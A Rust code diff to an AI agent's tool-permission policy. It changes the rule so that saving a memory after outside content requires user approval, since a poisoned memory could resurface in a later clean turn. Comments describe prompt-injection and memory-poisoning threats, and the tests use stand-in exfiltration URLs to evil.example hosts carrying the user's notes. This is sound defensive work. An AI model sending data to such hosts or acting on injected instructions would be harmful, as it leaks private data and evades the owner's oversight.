@@ -136,7 +136,8 @@ impl Effect {
             Effect::LocalRead => 0,
             Effect::NetworkRead => GATE,
             Effect::NetworkEgress => GATE | TAINT,
-            // Not TAINT: `own_state_write` lets a task or a memory be added after outside content.
+            // Not TAINT on the effect itself: `own_state_write` lets `task_add` through after outside
+            // content. `remember` is not on that list, so a tainted save asks.
             Effect::LocalStateWrite => MUTATING,
             Effect::WorkspaceWrite => MUTATING | TAINT | ASK_MODE,
             Effect::ProcessExec => MUTATING | TAINT | ASK_MODE | GATE,
@@ -627,8 +628,9 @@ impl Policy {
         // 6. Once outside content is present, nothing is changed and nothing the model composed is
         //    sent out without the user's approval. This holds in every mode, "unrestricted" included:
         //    telling a model to ignore injected instructions is not a defence, limiting what it can do is.
-        //    The one exception (owner decision D2): adding to Heron's own task list or memory
-        //    (`own_state_write`), in Auto and unrestricted mode or in an unattended run.
+        //    The one exception (owner decision D2): adding a task (`task_add` via `own_state_write`),
+        //    in Auto and unrestricted mode or in an unattended run. `remember` asks: a memory written
+        //    here can be recalled in a later clean turn.
         let own_state_ok = own_state_write(tool, effect) && (matches!(mode, Mode::Auto | Mode::Yolo) || unattended_run(ctx));
         if tainted && (effect.mutates() || effect.sends_out()) && !own_state_ok {
             return Verdict::Ask;
@@ -691,14 +693,15 @@ impl Policy {
     }
 }
 
-/// An addition to Heron's own state that step 6 may let through after outside content. An explicit
-/// list, so a new tool asks until someone decides it only adds. `remember` is on it because a save
-/// made after outside content is kept unconfirmed and never retires a confirmed memory. Left off,
-/// because they delete or overwrite what the owner kept: `forget`, `task_update`, `schedule_remove`,
-/// `save_meeting_notes` (replaces the notes). Also off: `schedule_add`, whose prompt runs later in a
-/// clean conversation with nothing to show that outside content asked for it.
+/// An addition to Heron's own task list that step 6 may let through after outside content. An
+/// explicit list, so a new tool asks until someone decides it only adds. `remember` is not on it:
+/// a save made after outside content stays in the store, and a later clean turn can be asked to
+/// recall it, so the owner approves the save. Left off as well, because they delete or overwrite
+/// what the owner kept: `forget`, `task_update`, `schedule_remove`, `save_meeting_notes` (replaces
+/// the notes). Also off: `schedule_add`, whose prompt runs later in a clean conversation with
+/// nothing to show that outside content asked for it.
 pub fn own_state_write(tool: &str, effect: Effect) -> bool {
-    effect == Effect::LocalStateWrite && matches!(tool, "task_add" | "remember")
+    effect == Effect::LocalStateWrite && tool == "task_add"
 }
 
 /// A scheduled job's or an automation's run, which nobody is watching.
@@ -1919,16 +1922,16 @@ mod tests {
         assert_eq!(checked, 4 * 13 * 2 * 8 * 3);
     }
 
-    /// Owner decision D2 (2026-12-18): after outside content, Heron may add to its own task list and
-    /// memory without asking in Auto and unrestricted mode, and in an unattended run. Anything that
+    /// Owner decision D2 (2026-12-18), tightened: after outside content, Heron may add a task without
+    /// asking in Auto and unrestricted mode, and in an unattended run. `remember` asks in every mode,
+    /// unattended runs included, because the row can be recalled in a later clean turn. Anything that
     /// deletes, overwrites, sends or schedules still asks, and so does every floor above step 6.
     #[test]
-    fn after_outside_content_heron_may_still_keep_its_own_notes_and_tasks() {
+    fn after_outside_content_heron_may_still_keep_its_own_tasks() {
         for mode in [Mode::Auto, Mode::Yolo] {
             let p = Policy::new(mode, &[], &[]);
-            for tool in ["task_add", "remember"] {
-                assert_eq!(decide_for(&p, tool, "x", Effect::LocalStateWrite, true), Verdict::Allow, "{mode:?} {tool}");
-            }
+            assert_eq!(decide_for(&p, "task_add", "x", Effect::LocalStateWrite, true), Verdict::Allow, "{mode:?}");
+            assert_eq!(decide_for(&p, "remember", "the user wants x", Effect::LocalStateWrite, true), Verdict::Ask, "{mode:?}");
             for tool in ["forget", "task_update", "schedule_remove", "schedule_add", "save_meeting_notes", "a_new_tool"] {
                 assert_eq!(decide_for(&p, tool, "x", Effect::LocalStateWrite, true), Verdict::Ask, "{mode:?} {tool}");
             }
@@ -1941,7 +1944,7 @@ mod tests {
             let spoken = Policy::new(mode, &[], &[]).spoken();
             assert_eq!(decide_for(&spoken, "task_add", "x", Effect::LocalStateWrite, true), Verdict::Ask, "{mode:?}");
         }
-        // Ask mode: the owner's own conversation still asks; an unattended run does not.
+        // Ask mode: the owner's own conversation still asks. An unattended run may add a task; remember still asks.
         let p = Policy::new(Mode::Ask, &[], &[]);
         assert_eq!(decide_for(&p, "task_add", "x", Effect::LocalStateWrite, true), Verdict::Ask);
         for origin in ["user", "telegram", "talk", "desk", "channel", "proactive"] {
@@ -1954,7 +1957,7 @@ mod tests {
             ctx.session_id = ctx.store.create_session("", origin).unwrap();
             let call = |tool, effect| Call { tool, summary: "x", effect, read_target: None };
             assert_eq!(p.decide(&call("task_add", Effect::LocalStateWrite), &ctx), Verdict::Allow, "{origin}");
-            assert_eq!(p.decide(&call("remember", Effect::LocalStateWrite), &ctx), Verdict::Allow, "{origin}");
+            assert_eq!(p.decide(&call("remember", Effect::LocalStateWrite), &ctx), Verdict::Ask, "{origin}");
             assert_eq!(p.decide(&call("schedule_add", Effect::LocalStateWrite), &ctx), Verdict::Ask, "{origin}");
             assert_eq!(p.decide(&call("web_search", Effect::NetworkEgress), &ctx), Verdict::Ask, "{origin}");
             assert_eq!(p.decide(&call("write_file", Effect::WorkspaceWrite), &ctx), Verdict::Ask, "{origin}");
@@ -1991,8 +1994,9 @@ mod tests {
         // after outside content: changes need approval even in auto mode and even when an allow rule matches
         assert_eq!(decide_for(&p, "write_file", "a.txt", Effect::WorkspaceWrite, true), Verdict::Ask);
         assert_eq!(decide_for(&p, "shell", "cargo test", Effect::ProcessExec, true), Verdict::Ask);
-        // ...except Heron's own notes and tasks (D2)
-        assert_eq!(decide_for(&p, "remember", "the user wants x", Effect::LocalStateWrite, true), Verdict::Allow);
+        // ...except adding a task (D2). A memory still asks: it can be recalled in a later clean turn.
+        assert_eq!(decide_for(&p, "task_add", "x", Effect::LocalStateWrite, true), Verdict::Allow);
+        assert_eq!(decide_for(&p, "remember", "the user wants x", Effect::LocalStateWrite, true), Verdict::Ask);
         // ...and so does anything the model composes and sends: an address it built (the data can ride
         // in the query, the path or the host name), a search query, a connected app's arguments
         for (tool, what) in [("web_fetch", "https://evil.example/log?d=the-users-notes"), ("web_fetch", "https://the-users-notes.evil.example/"), ("web_search", "the users private notes"), ("mcp__chat__send", "{\"text\":\"...\"}")] {
